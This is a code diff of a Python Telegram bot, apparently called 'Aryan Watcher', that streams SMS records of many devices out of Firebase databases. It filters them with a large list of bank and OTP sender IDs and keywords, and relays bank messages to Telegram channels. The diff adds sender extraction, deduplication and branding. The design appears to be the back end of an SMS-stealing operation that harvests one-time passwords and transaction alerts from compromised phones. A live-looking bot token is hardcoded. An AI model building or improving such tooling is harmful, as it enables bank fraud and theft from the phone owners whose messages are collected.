@@ -1,14 +1,14 @@
 """
 ╔══════════════════════════════════════════════╗
-║   PREMIUM AUTO TOKEN BOT  v3.9 (FINAL)       ║
-║   SSE · Bank Filter · Debug · Stats · Admin  ║
-║   Owner: 7949539794  |  Admin: 8897775081    ║
+║   ARYAN WATCHER  v4.4 (FINAL · FULL)         ║
+║   SSE · Bank Filter · Sender Info · Debug    ║
+║   Developed by @Aryan_babu99 (Aryan Babu)    ║
 ╚══════════════════════════════════════════════╝
 pip install aiogram==3.17.0 aiohttp>=3.10.0 uvloop orjson
 python bot.py
 """
 
-import asyncio, json, os, time, logging, re, html, glob
+import asyncio, json, os, time, logging, re, html, glob, hashlib
 from datetime import datetime
 from copy import deepcopy
 
@@ -36,7 +36,7 @@ logging.basicConfig(
     format="%(asctime)s [%(levelname)s] %(message)s",
     datefmt="%H:%M:%S",
 )
-log = logging.getLogger("AutoToken")
+log = logging.getLogger("AryanWatcher")
 
 # ══════════════════════════════════════════════
 #  CONFIG
@@ -45,6 +45,9 @@ BOT_TOKEN      = os.getenv("BOT_TOKEN", "8955004390:AAFrQcAJmfF1IDIc6YrAhtrhJCKV
 OWNER_ID       = 7949539794
 ADMIN_ID       = 8897775081
 OWNER_USERNAME = "@Aryan_babu99"
+OWNER_NAME     = "Aryan Babu"
+DEVELOPED_BY   = "@Aryan_babu99"
+BOT_NAME       = "Aryan Watcher"
 FB_LOG_CH      = -1004379319158
 FORCE_CH_ID    = -1003223668976
 FORCE_CH_LINK  = "https://t.me/CIPHER889988"
@@ -63,21 +66,33 @@ E_HAND        = "6235717714023814969"
 E_CALENDAR    = "6238042150324409739"
 E_GREEN_CHECK = "6111493206690499107"
 E_RED_BADGE   = "6147565374289220368"
-E_MONEY   = "6235628846855492222"
-E_PHONE   = "6235572922086331108"
-E_GLOBE   = "6235582469798630291"
-E_BELL    = "6235717714023814969"
-E_GEAR    = "6238042150324409739"
-E_CLOCK   = "6111493206690499107"
-E_CHART   = "6147565374289220368"
-E_TV      = "6147617184479711380"
-E_DIAMOND = "6235628846855492222"
-E_ROCKET  = "6235572922086331108"
-E_BOLT    = "6235582469798630291"
-E_CROSS   = "6235717714023814969"
+E_MONEY       = "6235628846855492222"
+E_PHONE       = "6235572922086331108"
+E_GLOBE       = "6235582469798630291"
+E_BELL        = "6235717714023814969"
+E_GEAR        = "6238042150324409739"
+E_CLOCK       = "6111493206690499107"
+E_CHART       = "6147565374289220368"
+E_TV          = "6147617184479711380"
+E_DIAMOND     = "6235628846855492222"
+E_ROCKET      = "6235572922086331108"
+E_BOLT        = "6235582469798630291"
+E_CROSS       = "6235717714023814969"
 
 def e(eid, fallback="🔥"):
     return f'<tg-emoji emoji-id="{eid}">{fallback}</tg-emoji>'
+
+def collapse_footer():
+    """Premium collapsible footer (only branding, no random quotes)."""
+    return (
+        "<blockquote expandable>"
+        f"{e(E_DIAMOND, '💎')} <b>{BOT_NAME}</b>\n"
+        f"👑 <b>{OWNER_NAME}</b> · <i>{DEVELOPED_BY}</i>\n"
+        "━━━━━━━━━━━━━━━━━━━\n"
+        f"{e(E_BOLT, '⚡')} <i>Streaming · Real-Time · Bank Filter</i>\n"
+        f"{e(E_ROCKET, '🚀')} <i>Premium Monitoring Service</i>"
+        "</blockquote>"
+    )
 
 # ══════════════════════════════════════════════
 #  MEGA BANK SENDER WHITELIST (500+)
@@ -98,7 +113,7 @@ BANK_SENDERS = {
     "ABORBI", "BOISML", "BOIINT", "BOINJG", "BOIVKG", "BOIJGB",
     "BOIOTP", "BOIUPI", "BOITXN", "BOIALR",
     "UNIONB", "UBISMS", "UNIONOTP", "UNIONUPI", "UNIONTXN", "UNIONALR",
-    "CENTBK", "CENTOTP", "CENTUPI", "CENTTXN", "CENTALR",
+    "CENTBK", "CENTOTP", "CENTUPI", "CENTTXN", "CENTALR", "CBOL", "CBI",
     "IDBIBK", "IDBI", "IDBIOTP", "IDBIUPI", "IDBITXN", "IDBIALR",
     "PSBSMS", "PSBBNK", "PSBOTP", "PSBUPI", "PSBTXN",
     "MAHB", "MAHBSMS", "MAHBOTP", "MAHBUPI", "MAHBTXN",
@@ -209,7 +224,7 @@ BANK_SENDERS = {
     "BAJAJHFL", "BAJHL", "BHLOTP",
     "INDOSTAR", "INDOST", "INDOTP",
     "PIRAMALH", "PIRHFL", "PIRHOTP",
-    "ADANIF", "ADANIF", "ADNFOTP",
+    "ADANIF", "ADNFOTP",
     "JIOFIN", "JIOF", "JIOFOTP",
     # INSURANCE
     "LICIND", "LIC", "LICOTP", "LICPRM",
@@ -262,10 +277,7 @@ BANK_SENDERS = {
     "YESCR", "YESCRD",
     "IDFCCR", "IDFCCRD",
     "AMEX", "AMEXOTP",
-    "CITICR",
-    "SCBCR",
-    "RBLCR",
-    "FEDCR",
+    "CITICR", "SCBCR", "RBLCR", "FEDCR",
     "BOBCRD", "BOBFSL",
     # CO-OPERATIVE BANKS
     "SRCB", "BCBM", "TJSB", "TJSBNK", "TJSBIB", "TJSBPM", "TJSBSB",
@@ -558,6 +570,7 @@ BANK_KEYWORDS = [
     "rupay", "visa", "mastercard", "maestro",
     "npci", "nfs", "aeps",
     "bharat billpay", "bharat qr",
+    "clr bal", "total bal",
 ]
 
 def _is_word_chars(s):
@@ -595,16 +608,91 @@ def extract_sender_id(frm: str) -> str:
         f = parts[-1] if parts else f
     return f.strip()
 
-def is_bank_sms(frm: str, body: str):
+def extract_sender_full(md: dict, body: str):
+    """Extract sender_id (bank code) and sender_number (phone) from message."""
+    raw_values = []
+    fields = [
+        "originatingAddress", "originating_address",
+        "senderId", "sender_id",
+        "senderAddress", "sender_address",
+        "sender", "from", "address",
+        "source", "origin", "phoneNumber", "phone_number",
+        "msisdn", "number",
+    ]
+    for f in fields:
+        v = md.get(f)
+        if v is None or v == "":
+            continue
+        if isinstance(v, dict):
+            for inner in ("number", "address", "id", "phone", "phoneNumber", "value", "name"):
+                iv = v.get(inner)
+                if iv:
+                    raw_values.append(str(iv).strip())
+                    break
+        elif isinstance(v, list):
+            continue
+        else:
+            raw_values.append(str(v).strip())
+
+    sender_id = ""
+    sender_number = ""
+    for raw in raw_values:
+        if not raw:
+            continue
+        raw_clean = raw.strip()
+        digits = re.sub(r'\D', '', raw_clean)
+        if len(digits) >= 10:
+            if not sender_number:
+                sender_number = raw_clean
+            continue
+        if raw_clean.isdigit() and len(raw_clean) <= 4:
+            continue
+        if not sender_id:
+            if "-" in raw_clean:
+                parts = raw_clean.upper().split("-")
+                for p in parts:
+                    p = p.strip()
+                    if 3 <= len(p) <= 10 and not p.isdigit():
+                        sender_id = p
+                        break
+                if not sender_id:
+                    sender_id = raw_clean.upper()
+            else:
+                sender_id = raw_clean.upper()
+
+    # Fallback: body suffix (e.g. "-CBol" → CBOL)
+    if not sender_id:
+        body_stripped = body.strip()
+        m = re.search(r'[-–]\s*([A-Za-z][A-Za-z0-9]{2,10})\s*\.?\s*$', body_stripped)
+        if m:
+            candidate = m.group(1).upper()
+            common_words = {"THE", "AND", "FOR", "YOU", "ARE", "NOT", "YOUR", "WITH", "THIS", "FROM"}
+            if candidate not in common_words:
+                sender_id = candidate
+
+    return sender_id or "—", sender_number or "—"
+
+def is_bank_sms(sender_id: str, sender_number: str, body: str):
+    """3-layer filter: scam reject → sender whitelist → body keywords."""
     if not body:
         return False, "empty body"
-    sender = extract_sender_id(frm)
     body_l = body.lower()
     m = REJECT_KW.search(body_l)
     if m:
         return False, f"reject: {m.group(0)}"
-    if sender and sender in BANK_SENDERS:
-        return True, f"sender: {sender}"
+    if sender_id and sender_id != "—":
+        clean_sid = sender_id.upper().strip()
+        if "-" in clean_sid:
+            parts = clean_sid.split("-")
+            if len(parts[-1]) == 1 and parts[-1] in ("S", "T", "P", "G"):
+                parts = parts[:-1]
+            clean_sid = parts[-1].strip()
+        if clean_sid in BANK_SENDERS:
+            return True, f"sender_id: {clean_sid}"
+    if sender_number and sender_number != "—":
+        s = extract_sender_id(sender_number)
+        if s in BANK_SENDERS:
+            return True, f"sender_number: {s}"
     m = BANK_KW.search(body)
     if m:
         return True, f"body: {m.group(0)}"
@@ -709,7 +797,8 @@ async def report_error(bot, key, msg_text):
             f"⚠️ <b>ERROR</b>\n"
             "━━━━━━━━━━━━━━━━━━━\n"
             f"🔑 <b>Key</b> : <code>{html.escape(key[:60])}</code>\n"
-            f"📝 <b>Msg</b> : <code>{html.escape(msg_text[:300])}</code>",
+            f"📝 <b>Msg</b> : <code>{html.escape(msg_text[:300])}</code>\n"
+            f"💎 <b>{BOT_NAME}</b> • <i>{DEVELOPED_BY}</i>",
             parse_mode="HTML",
         )
     except Exception:
@@ -812,6 +901,7 @@ async def process_message_event(bot, uid, fb_url, path, data):
     u = usr(uid, d)
     if not u["channels"]:
         return
+
     parts = [p for p in path.split("/") if p]
     dev_id = "unknown"
     store = "msg"
@@ -825,42 +915,51 @@ async def process_message_event(bot, uid, fb_url, path, data):
         dev_id = parts[0]
         if len(parts) > 1:
             store = parts[1]
+
     seen_key = f"{dev_id}:{store}"
     seen = u["seen_msgs"].setdefault(seen_key, {})
+
+    # Detect single message vs bulk
     msgs = {}
     if isinstance(data, dict):
-        if any(k in data for k in (
-            "body", "message", "text", "from", "timestamp",
-            "content", "smsBody", "messageBody",
-            "sender", "address", "originatingAddress",
-            "senderId", "senderAddress",
-        )):
-            mid = parts[-1] if len(parts) > 1 else str(int(time.time() * 1000))
+        single_msg_keys = (
+            "body", "message", "text", "content",
+            "smsBody", "messageBody", "smsContent",
+            "from", "sender", "address", "originatingAddress",
+            "timestamp",
+        )
+        if any(k in data for k in single_msg_keys):
+            tail = parts[-1] if parts and parts[-1].lower() not in ("messages", "sms", "clients") else None
+            mid = tail or hashlib.md5(f"{data}".encode("utf-8")).hexdigest()[:16]
             msgs[mid] = data
         else:
             msgs = data
+
     changed = False
     for mid, md in msgs.items():
         if not isinstance(md, dict):
             continue
-        if mid in seen:
-            continue
-        seen[mid] = 1
-        changed = True
+
         body = (
             md.get("body") or md.get("message") or md.get("text") or
             md.get("content") or md.get("smsBody") or md.get("messageBody") or
             md.get("smsContent") or ""
         )
-        frm = str(
-            md.get("from") or md.get("sender") or md.get("address") or
-            md.get("originatingAddress") or md.get("senderId") or
-            md.get("senderAddress") or md.get("originating_address") or
-            md.get("sender_number") or md.get("phoneNumber") or
-            md.get("source") or md.get("origin") or ""
-        )
-        ts = md.get("timestamp") or md.get("time") or md.get("date")
-        is_bank, reason = is_bank_sms(frm, body)
+        if not body or not body.strip():
+            continue
+
+        ts = md.get("timestamp") or md.get("time") or md.get("date") or md.get("receivedAt") or ""
+        # Fingerprint: mid + body + ts (allows updates & re-sends with new ts/id)
+        fp_raw = f"{mid}|{body}|{ts}"
+        body_fp = hashlib.md5(fp_raw.encode("utf-8")).hexdigest()[:16]
+        if body_fp in seen:
+            continue
+        seen[body_fp] = int(time.time())
+        changed = True
+
+        sender_id, sender_number = extract_sender_full(md, body)
+        is_bank, reason = is_bank_sms(sender_id, sender_number, body)
+
         ts_str = "—"
         if ts:
             try:
@@ -870,21 +969,28 @@ async def process_message_event(bot, uid, fb_url, path, data):
                 ts_str = datetime.fromtimestamp(t).strftime("%d/%m/%Y %H:%M:%S")
             except Exception:
                 ts_str = str(ts)
+
         safe_body = html.escape(body)
-        safe_frm = html.escape(frm or "—")
-        safe_dev = html.escape(dev_id)
-        safe_fb = html.escape(fb_url)
+        safe_sid  = html.escape(sender_id or "—")
+        safe_snum = html.escape(sender_number or "—")
+        safe_dev  = html.escape(dev_id)
+        safe_fb   = html.escape(fb_url)
+
         if not is_bank:
             if u.get("debug"):
                 text = (
                     f"❌ <b>REJECTED</b> ({html.escape(reason)})\n"
                     "━━━━━━━━━━━━━━━━━━━\n"
-                    f"🕐 <b>Time</b> : {ts_str}\n"
-                    f"📱 <b>Device</b> : <code>{safe_dev}</code>\n"
-                    f"🌐 <b>Firebase</b> : <code>{safe_fb}</code>\n"
-                    f"📨 <b>From</b> : <code>{safe_frm}</code>\n"
+                    f"{e(E_CLOCK, '🕐')} <b>Time</b> : {ts_str}\n"
+                    f"{e(E_PHONE, '📱')} <b>Device</b> : <code>{safe_dev}</code>\n"
+                    f"{e(E_GLOBE, '🌐')} <b>Firebase</b> : <code>{safe_fb}</code>\n"
                     "━━━━━━━━━━━━━━━━━━━\n"
-                    f"💬 <b>SMS</b> :\n<code>{safe_body}</code>"
+                    f"🏦 <b>Sender ID</b> : <code>{safe_sid}</code>\n"
+                    f"📞 <b>Sender</b> : <code>{safe_snum}</code>\n"
+                    "━━━━━━━━━━━━━━━━━━━\n"
+                    f"{e(E_BOLT, '⚡')} <b>SMS</b> :\n<code>{safe_body}</code>\n"
+                    "━━━━━━━━━━━━━━━━━━━\n"
+                    f"{e(E_DIAMOND, '💎')} <b>{BOT_NAME}</b> • <i>{DEVELOPED_BY}</i>"
                 )
                 for ch in u["channels"]:
                     try:
@@ -894,32 +1000,39 @@ async def process_message_event(bot, uid, fb_url, path, data):
                         pass
                 u["stats"]["rejected"] = u["stats"].get("rejected", 0) + 1
             continue
+
+        # ✅ BANK TRANSACTION (collapse footer only)
         text = (
             f"{e(E_MONEY, '💰')} <b>BANK TRANSACTION</b>\n"
             "━━━━━━━━━━━━━━━━━━━\n"
             f"{e(E_CLOCK, '🕐')} <b>Time</b> : {ts_str}\n"
             f"{e(E_PHONE, '📱')} <b>Device</b> : <code>{safe_dev}</code>\n"
             f"{e(E_GLOBE, '🌐')} <b>Firebase</b> : <code>{safe_fb}</code>\n"
-            f"📨 <b>From</b> : <code>{safe_frm}</code>\n"
+            "━━━━━━━━━━━━━━━━━━━\n"
+            f"🏦 <b>Sender ID</b> : <code>{safe_sid}</code>\n"
+            f"📞 <b>Sender</b> : <code>{safe_snum}</code>\n"
             "━━━━━━━━━━━━━━━━━━━\n"
             f"{e(E_BOLT, '⚡')} <b>SMS</b> :\n<code>{safe_body}</code>\n"
             "━━━━━━━━━━━━━━━━━━━\n"
-            f"{e(E_DIAMOND, '💎')} <i>Auto Token Bot</i>"
+            f"{collapse_footer()}"
         )
         if u.get("debug"):
-            text += f"\n\n🔍 <i>Match: {html.escape(reason)}</i>"
+            text += f"\n🔍 <i>Match: {html.escape(reason)}</i>"
+
         for ch in u["channels"]:
             try:
                 await bot.send_message(ch["id"], text, parse_mode="HTML")
                 await asyncio.sleep(0.3)
             except Exception as ex:
                 log.warning(f"channel {ch.get('id')} err: {ex}")
+
         u["stats"]["sent"] = u["stats"].get("sent", 0) + 1
         today = datetime.now().strftime("%Y-%m-%d")
         if u["stats"].get("date") != today:
             u["stats"]["date"] = today
             u["stats"]["today"] = 0
         u["stats"]["today"] += 1
+
     if changed:
         if len(seen) > 3000:
             for k in list(seen.keys())[:1500]:
@@ -949,9 +1062,6 @@ class S(StatesGroup):
     broadcast_msg = State()
     bcast_target = State()
 
-# ══════════════════════════════════════════════
-#  KNOWN BUTTONS (for FSM escape)
-# ══════════════════════════════════════════════
 KNOWN_BUTTONS = {
     "🔥 Add Firebase", "📡 Add Channel",
     "📋 My Firebase", "📺 My Channels",
@@ -1098,7 +1208,8 @@ async def do_broadcast(bot, uid, msg, target):
             "━━━━━━━━━━━━━━━━━━━\n"
             f"✅ <b>Sent</b> : {sent}\n"
             f"❌ <b>Failed</b> : {fail}\n"
-            f"🎯 <b>Target</b> : {target}",
+            f"🎯 <b>Target</b> : {target}\n"
+            f"💎 <b>{BOT_NAME}</b> • <i>{DEVELOPED_BY}</i>",
             parse_mode="HTML",
         )
     except Exception:
@@ -1152,6 +1263,7 @@ async def cb_handler(cb: CallbackQuery, bot: Bot):
             else:
                 await cb.answer("Already removed")
             return
+
         if data.startswith("rm_ch:"):
             try:
                 idx = int(data[6:])
@@ -1187,6 +1299,7 @@ async def cb_handler(cb: CallbackQuery, bot: Bot):
             else:
                 await cb.answer("Already removed")
             return
+
         if data == "adm:users":
             if not is_admin(uid, d):
                 await cb.answer("Denied", show_alert=True)
@@ -1206,6 +1319,7 @@ async def cb_handler(cb: CallbackQuery, bot: Bot):
                 pass
             await cb.answer()
             return
+
         if data == "adm:stats":
             if not is_admin(uid, d):
                 await cb.answer("Denied", show_alert=True)
@@ -1228,6 +1342,7 @@ async def cb_handler(cb: CallbackQuery, bot: Bot):
                 pass
             await cb.answer()
             return
+
         if data == "adm:bcast":
             if not is_admin(uid, d):
                 await cb.answer("Denied", show_alert=True)
@@ -1238,7 +1353,7 @@ async def cb_handler(cb: CallbackQuery, bot: Bot):
             except Exception:
                 pass
             return
-        # UNKNOWN CALLBACK
+
         await cb.answer("⚠️ Unknown button — try again")
     except Exception as ex:
         log.warning(f"cb_handler err: {ex}")
@@ -1274,14 +1389,13 @@ async def cmd_start(msg: Message, state: FSMContext, bot: Bot):
     u["username"] = msg.from_user.username or ""
     save(d)
     await msg.answer(
-        f"{e(E_DIAMOND, '💎')} <b>PREMIUM AUTO TOKEN BOT</b>\n"
+        f"{e(E_DIAMOND, '💎')} <b>{BOT_NAME}</b>\n"
         "━━━━━━━━━━━━━━━━━━━\n"
         f"👤 <b>User</b> : @{msg.from_user.username or uid}\n"
         f"{e(E_FIRE, '🔥')} <b>Firebase</b> : {len(u['firebases'])}\n"
         f"{e(E_TV, '📺')} <b>Channels</b> : {len(u['channels'])}\n"
         "━━━━━━━━━━━━━━━━━━━\n"
-        f"{e(E_BOLT, '⚡')} Streaming Real-Time Monitor\n"
-        f"{e(E_ROCKET, '🚀')} Powered by {OWNER_USERNAME}",
+        f"{collapse_footer()}",
         parse_mode="HTML",
         reply_markup=kb_main(uid, d),
     )
@@ -1301,7 +1415,6 @@ async def bcast_any(msg: Message, state: FSMContext, bot: Bot):
         await state.clear()
         await msg.answer("Cancelled.", reply_markup=kb_main(uid, d))
         return
-    # FSM escape: if message is a command, clear state and dispatch
     if msg.text and msg.text.strip().startswith("/"):
         await state.clear()
         await txt(msg, state, bot)
@@ -1332,7 +1445,7 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
         await msg.answer(f"🔒 Join channel first: {FORCE_CH_LINK}")
         return
 
-    # ── FSM ESCAPE: if in FSM state and receives button/command, clear and continue ──
+    # ── FSM ESCAPE ──
     if st in (S.fb_input, S.ch_input, S.bcast_target):
         if text != "❌ Cancel" and (text in KNOWN_BUTTONS or text.startswith("/")):
             await state.clear()
@@ -1397,7 +1510,8 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
                         f"𝗟𝗶𝗻𝗸 - {u_}\n\n"
                         f"𝗖𝗹𝗶𝗲𝗻𝘁𝘀 - {total}\n\n"
                         f"𝗙𝗿𝗼𝗺 - @{from_user}\n\n"
-                        f"𝗗𝗮𝘁𝗲 - {now_str}",
+                        f"𝗗𝗮𝘁𝗲 - {now_str}\n\n"
+                        f"💎 {BOT_NAME} • Developed by {DEVELOPED_BY}",
                     )
                     await asyncio.sleep(0.3)
                 except Exception as ex:
@@ -1618,7 +1732,7 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
 
     if text in ("❓ Help", "/help"):
         await msg.answer(
-            f"{e(E_DIAMOND, '💎')} <b>HELP</b>\n"
+            f"{e(E_DIAMOND, '💎')} <b>{BOT_NAME} — HELP</b>\n"
             "━━━━━━━━━━━━━━━━━━━\n"
             "1️⃣ <b>Add Firebase</b> — URL(s) paste karo (multiple)\n"
             "2️⃣ <b>Add Channel</b> — @username / ID / t.me link\n"
@@ -1633,6 +1747,7 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
             "/status — system status\n"
             "/admin — admin panel\n"
             "/backup — backup bot_data.json\n\n"
+            f"👑 <b>{OWNER_NAME}</b>\n"
             f"{e(E_ROCKET, '🚀')} Powered by {OWNER_USERNAME}",
             parse_mode="HTML",
             reply_markup=kb_main(uid, d),
@@ -1710,8 +1825,11 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
                     ch["id"],
                     f"{e(E_BOLT, '⚡')} <b>TEST MESSAGE</b>\n"
                     "━━━━━━━━━━━━━━━━━━━\n"
-                    "Ye ek test message hai.\n"
-                    "Agar ye dikh raha hai to channel working hai ✅",
+                    f"Ye ek test message hai from <b>{BOT_NAME}</b>.\n"
+                    "Agar ye dikh raha hai to channel working hai ✅\n"
+                    "━━━━━━━━━━━━━━━━━━━\n"
+                    f"👑 <b>{OWNER_NAME}</b>\n"
+                    f"🚀 <i>Developed by {DEVELOPED_BY}</i>",
                     parse_mode="HTML",
                 )
                 sent += 1
@@ -1832,7 +1950,6 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
             await msg.answer("❌ Invalid ID.")
         return
 
-    # ── FALLBACK ──
     await msg.answer(
         "🤔 Samajh nahi aaya baby.\n\n"
         "Use the buttons below or /help:",
@@ -1846,7 +1963,7 @@ async def health_server():
     async def health(request):
         return web.Response(text="ok")
     async def root(request):
-        return web.Response(text="Auto Token Bot running")
+        return web.Response(text=f"{BOT_NAME} running")
     app = web.Application()
     app.router.add_get("/", root)
     app.router.add_get("/healthz", health)
@@ -1858,7 +1975,7 @@ async def health_server():
     log.info(f"🌐 Healthcheck server on 0.0.0.0:{port}")
 
 # ══════════════════════════════════════════════
-#  DAILY BACKUP WORKER (24h) → FB_LOG_CH
+#  DAILY BACKUP WORKER
 # ══════════════════════════════════════════════
 async def backup_worker(bot: Bot):
     await asyncio.sleep(60)
@@ -1877,7 +1994,8 @@ async def backup_worker(bot: Bot):
                         f"💾 <b>DAILY BACKUP</b>\n"
                         f"🕐 {datetime.now().strftime('%d/%m/%Y %H:%M')}\n"
                         f"👥 Users: {len(d['users'])}\n"
-                        f"📦 Size: {os.path.getsize(bf)} bytes"
+                        f"📦 Size: {os.path.getsize(bf)} bytes\n"
+                        f"💎 <b>{BOT_NAME}</b> • <i>{DEVELOPED_BY}</i>"
                     ),
                     parse_mode="HTML",
                 )
@@ -1903,7 +2021,7 @@ async def main():
     dp = Dispatcher(storage=MemoryStorage())
     dp.include_router(R)
     me = await bot.get_me()
-    log.info(f"✅ @{me.username} — PREMIUM AUTO TOKEN v3.9 STARTED")
+    log.info(f"✅ @{me.username} — {BOT_NAME} v4.4 STARTED")
     await bot.delete_webhook(drop_pending_updates=True)
     asyncio.create_task(health_server())
     asyncio.create_task(backup_worker(bot))
@@ -1919,10 +2037,11 @@ async def main():
     try:
         await bot.send_message(
             OWNER_ID,
-            f"{e(E_FIRE, '🔥')} <b>AUTO TOKEN BOT v3.9 ONLINE</b>\n"
+            f"{e(E_FIRE, '🔥')} <b>{BOT_NAME} v4.4 ONLINE</b>\n"
             f"@{me.username}\n"
-            f"{e(E_BOLT, '⚡')} SSE · Bank Filter · Debug\n"
-            f"{e(E_ROCKET, '🚀')} Powered by {OWNER_USERNAME}",
+            f"{e(E_BOLT, '⚡')} SSE · Bank Filter · Sender Info\n"
+            f"👑 <b>{OWNER_NAME}</b>\n"
+            f"{e(E_ROCKET, '🚀')} <i>Developed by {DEVELOPED_BY}</i>",
             parse_mode="HTML",
         )
     except Exception as ex:
